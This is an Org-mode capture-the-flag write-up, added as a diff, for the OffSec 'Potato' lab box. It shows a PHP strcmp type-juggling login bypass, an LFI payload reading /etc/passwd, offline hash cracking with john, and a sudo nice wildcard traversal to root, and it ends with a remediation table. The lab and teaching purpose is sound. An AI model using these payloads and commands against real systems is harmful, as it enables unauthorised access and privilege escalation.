@@ -1,0 +1,190 @@
+#+TITLE: Potato
+#+AUTHOR:
+#+DATE: 2026-12-20
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+An easy Linux box from OffSec PG Play. Anonymous FTP on a non-standard port
+leaks a backup of =index.php=, which exposes a =strcmp()= auth check using
+loose comparison — a textbook PHP type-juggling bypass (array → =NULL= ==
+=0=). The hidden =/admin= panel then grants a session cookie without ever
+knowing the password. The dashboard's log viewer is a blind LFI: reading
+=/etc/passwd= hands over a =webadmin= hash, cracked with rockyou. Root falls
+to a sudo rule on =/bin/nice /notes/*= whose wildcard allows path traversal
+out of =/notes/= to run =/bin/sh= as root.
+
+* The chain
+#+begin_example
+(nmap: 22, 80, 2112)
+   │  anonymous FTP on 2112 → download index.php.bak + welcome.msg
+   ▼
+source review
+   │  strcmp() + loose == → PHP type juggling (password[]= → NULL == 0)
+   ▼
+/admin panel (fuzzed, not linked)
+   │  array password bypass → valid `pass` cookie → dashboard
+   ▼
+dashboard /admin/logs
+   │  POST `file` param → LFI → ../../../../etc/passwd leaks webadmin hash
+   ▼
+john + rockyou → webadmin SSH password
+   ▼
+webadmin  (ssh)
+   │  sudo -l → (ALL) /bin/nice /notes/*  (wildcard, no traversal guard)
+   ▼
+sudo nice /notes/../bin/sh → root
+#+end_example
+
+* Scope
+- Single host, address is =$ip= throughout.
+- Box: "Potato" (OffSec PG Play), credit to @Florianges.
+
+* Recon
+** Full TCP scan
+   #+begin_src sh
+   nmap -p- --min-rate 1000 $ip
+   nmap -p22,80,2112 -sC -sV $ip
+   #+end_src
+
+   | Port | Service | Version                 | Note                         |
+   |------+---------+-------------------------+------------------------------|
+   |   22 | ssh     | OpenSSH 8.2p1 (Ubuntu)  | main SSH                     |
+   |   80 | http    | Apache 2.4.41 (Ubuntu)  | title "Potato company"       |
+   | 2112 | ftp     | ProFTPD                 | anonymous login allowed      |
+
+   The non-standard FTP port (2112) with anonymous access is the obvious
+   first thread to pull.
+
+* FTP (2112) — leaked source
+   Anonymous login exposes two files; =welcome.msg= is noise, =index.php.bak=
+   is the prize.
+
+   #+begin_src sh
+   ftp $ip -P 2112          # user: anonymous
+   # prompt off; mget *     → welcome.msg, index.php.bak
+   #+end_src
+
+   The backup contains the login logic:
+
+   #+begin_src php
+   $pass = "<REDACTED>"; // note Change this password regularly
+   if ($_GET['login'] === "1") {
+     if (strcmp($_POST['username'], "admin") == 0 &&
+         strcmp($_POST['password'], $pass) == 0) {
+       // success → setcookie('pass', $pass, ...)
+     }
+   }
+   #+end_src
+
+   =strcmp()= is binary-safe and expects *strings*. Hand it an *array* and it
+   returns =NULL= instead of erroring. Because the check uses loose comparison
+   (===== not ======), =NULL == 0= evaluates to *true* — the password is
+   accepted without being known. Strict comparison (=====) would have caught
+   the type mismatch and returned false.
+
+* Web (80) — admin login bypass
+** Finding the panel
+   The root page shows no login form; =index.php.bak= implies one exists.
+   Fuzz for it:
+
+   #+begin_src sh
+   feroxbuster -u http://$ip/ -w directory-list-2.3-medium.txt
+   # → /admin/  /admin/index.php  /admin/logs/
+   #+end_src
+
+   =/admin/index.php= is the login form.
+
+** Type-juggling bypass
+   Submit the form, intercept in Burp, and turn the password field into an
+   array so =strcmp()= returns =NULL=:
+
+   #+begin_example
+   POST /admin/index.php?login=1 HTTP/1.1
+   Content-Type: application/x-www-form-urlencoded
+
+   username=admin&password[]=x
+   #+end_example
+
+   The response sets the =pass= cookie. Add that cookie (Cookie-Editor, or
+   just set it in the request) and the dashboard loads — the password's actual
+   value never mattered.
+
+* LFI → webadmin credentials
+   The dashboard's *Logs* page lets you pick a log file to display. In Burp
+   the request is a POST carrying a =file= parameter with the filename — a
+   classic Local File Inclusion surface.
+
+   #+begin_src sh
+   # POST body, file parameter:
+   file=../../../../../etc/passwd
+   #+end_src
+
+   =/etc/passwd= comes back and, beyond the system users, exposes a
+   =webadmin= entry carrying a password hash. Crack it offline:
+
+   #+begin_src sh
+   echo 'webadmin:<hash>' > webadmin.hash
+   john --wordlist=/usr/share/wordlists/rockyou.txt webadmin.hash
+   # → recovered password for webadmin
+   #+end_src
+
+* SSH — access as webadmin
+   The cracked password is reused for the SSH service:
+
+   #+begin_src sh
+   ssh webadmin@$ip
+   id        # uid=1001(webadmin) gid=1001(webadmin)
+   hostname  # serv
+   #+end_src
+
+* Privesc: webadmin → root
+** sudo enumeration
+   #+begin_src sh
+   sudo -l
+   #+end_src
+   #+begin_example
+   User webadmin may run the following commands on serv:
+       (ALL : ALL) /bin/nice /notes/*
+   #+end_example
+
+   =nice= runs an arbitrary program at a given priority — on GTFOBins it is a
+   straightforward shell vector when runnable via sudo. The rule *looks* like
+   it confines execution to =/notes/=, but the =/notes/*= wildcard is only a
+   prefix match: nothing stops =..= in the path.
+
+** Wildcard path traversal
+   Break out of =/notes/= and execute =/bin/sh= as root:
+
+   #+begin_src sh
+   cd /notes
+   sudo nice /notes/../bin/sh
+   # id → uid=0(root) gid=0(root) groups=0(root)
+   #+end_src
+
+   =/notes/../bin/sh= still matches =/notes/*= textually but resolves to
+   =/bin/sh=. Root shell.
+
+* Findings and remediation
+   | # | Finding                                   | Remediation                                     |
+   |---+-------------------------------------------+-------------------------------------------------|
+   | 1 | Anonymous FTP exposing source backup      | Disable anonymous FTP; never serve =.bak= files |
+   | 2 | =strcmp()= auth with loose comparison     | Use ===== (strict); reject non-string input     |
+   | 3 | Unlinked /admin panel (security by        | Real authentication, not obscurity              |
+   |   | obscurity)                                |                                                 |
+   | 4 | LFI via unsanitized =file= parameter      | Whitelist allowed files; no user-controlled     |
+   |   |                                           | paths in includes                               |
+   | 5 | Weak, crackable webadmin password         | Strong unique passwords; store proper hashes    |
+   | 6 | Password reuse (web hash ↔ SSH)           | Unique credential per service                   |
+   | 7 | sudo wildcard with no traversal guard     | Absolute paths only; drop =*=, validate args    |
+
+* Theme
+   No memory-corruption and no CVE: the whole chain is *trusting input and
+   trusting wildcards*. A loose =strcmp()=, an include that eats =../=, and a
+   sudo glob that never resolves the path — each a place where a string was
+   taken at face value instead of being validated.
+
+* References
+   - Box: https://portal.offsec.com/machine/potato-445/overview/details
+   - PHP type juggling / =strcmp()=: https://www.php.net/manual/en/function.strcmp.php
+   - GTFOBins =nice=: https://gtfobins.github.io/gtfobins/nice/#sudo
